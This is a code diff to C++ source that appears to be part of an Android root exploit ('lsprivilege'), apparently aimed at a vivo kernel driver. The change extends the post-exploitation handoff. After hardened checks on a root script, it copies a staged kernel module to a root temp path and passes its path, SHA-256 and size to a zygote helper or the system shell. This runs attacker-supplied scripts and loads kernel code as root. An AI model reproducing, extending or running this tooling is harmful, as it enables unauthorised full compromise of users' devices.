@@ -7,11 +7,15 @@
 #include "session/victim_process.hpp"
 
 #include "attack/ops.hpp"
+#include "session/kernel_module_transfer.hpp"
+#include "session/runtime_config.h"
 #include "session/zygote_handoff.h"
 #include "support/native_resource.hpp"
 
 #include <array>
 #include <poll.h>
+#include <string>
+#include <sys/stat.h>
 
 namespace lsprivilege::session::victim {
     /* Bounded verify read: a zombified child (vivo vr.ko tagB) leaves the
@@ -162,21 +166,73 @@ namespace lsprivilege::session::victim {
          * exploit parent killing this group on timeout. */
             if (setsid() < 0) _exit(1);
             errno = 0;
-            support::UniqueFd probe(open(script_path.data(), O_RDONLY | O_CLOEXEC));
-            pr_info("handoff: script open fd=%d errno=%d path=%s\n", probe.get(), errno,
-                    script_path.data());
-            if (helper_path[0]) {
-                pr_info("handoff: zygote helper path=%s\n", helper_path.data());
-                execl(helper_path.data(), "libzygote_exec.so", "0", "/system/bin/sh",
-                      script_path.data(), static_cast<char *>(nullptr));
-                pr_warning("execl zygote helper failed path=%s errno=%d\n",
-                           helper_path.data(), errno);
+            support::UniqueFd probe(open(script_path.data(), O_RDONLY | O_CLOEXEC | O_NOFOLLOW));
+            struct stat script_stat{};
+            if (!probe.valid() || fstat(probe.get(), &script_stat) != 0 ||
+                !S_ISREG(script_stat.st_mode) || script_stat.st_size <= 0) {
+                pr_warning("handoff: root script unavailable path=%s errno=%d size=%lld\n",
+                           script_path.data(), errno,
+                           static_cast<long long>(script_stat.st_size));
                 _exit(1);
             }
-            execl("/system/bin/sh", "sh", script_path.data(),
-                  static_cast<char *>(nullptr));
+            pr_info("handoff: script open fd=%d errno=%d path=%s\n", probe.get(), errno,
+                    script_path.data());
+            std::array<char, 320> module_path{};
+            std::array<char, 128> module_sha256{};
+            std::array<char, 32> module_size{};
+            if (session::kernel_module::staged()) {
+                std::string staged;
+                if (!session::kernel_module::copy_staged_to_root_temp(staged)) {
+                    pr_warning("handoff: kernel module copy failed errno=%d\n", errno);
+                    _exit(1);
+                }
+                const int path_length = snprintf(
+                    module_path.data(), module_path.size(), "%s", staged.c_str());
+                const int sha256_length = snprintf(
+                    module_sha256.data(), module_sha256.size(), "%s",
+                    session::kernel_module::expected_sha256().c_str());
+                const int size_length = snprintf(
+                    module_size.data(), module_size.size(), "%llu",
+                    static_cast<unsigned long long>(
+                        session::kernel_module::expected_size()));
+                if (path_length < 0 ||
+                    static_cast<size_t>(path_length) >= module_path.size() ||
+                    sha256_length < 0 ||
+                    static_cast<size_t>(sha256_length) >= module_sha256.size() ||
+                    size_length < 0 ||
+                    static_cast<size_t>(size_length) >= module_size.size()) {
+                    pr_warning("handoff: kernel module metadata too long\n");
+                    unlink(staged.c_str());
+                    _exit(1);
+                }
+                pr_info("handoff: kernel module temp=%s sha256=%s size=%s\n",
+                        module_path.data(), module_sha256.data(), module_size.data());
+            }
+            if (helper_path[0]) {
+                pr_info("handoff: zygote helper path=%s\n", helper_path.data());
+                if (module_path[0]) {
+                    execl(helper_path.data(), "libzygote_exec.so", "0", "/system/bin/sh",
+                          script_path.data(), module_path.data(), module_sha256.data(),
+                          module_size.data(), static_cast<char *>(nullptr));
+                } else {
+                    execl(helper_path.data(), "libzygote_exec.so", "0", "/system/bin/sh",
+                          script_path.data(), static_cast<char *>(nullptr));
+                }
+                pr_warning("execl zygote helper failed path=%s errno=%d\n",
+                           helper_path.data(), errno);
+                if (module_path[0]) unlink(module_path.data());
+                _exit(1);
+            }
+            if (module_path[0]) {
+                execl("/system/bin/sh", "sh", script_path.data(), module_path.data(),
+                      module_sha256.data(), module_size.data(), static_cast<char *>(nullptr));
+            } else {
+                execl("/system/bin/sh", "sh", script_path.data(),
+                      static_cast<char *>(nullptr));
+            }
             pr_warning("execl root script failed path=%s errno=%d\n",
                        script_path.data(), errno);
+            if (module_path[0]) unlink(module_path.data());
             _exit(1);
         }
         pr_info("handoff: root shell worker pid=%d\n", worker);
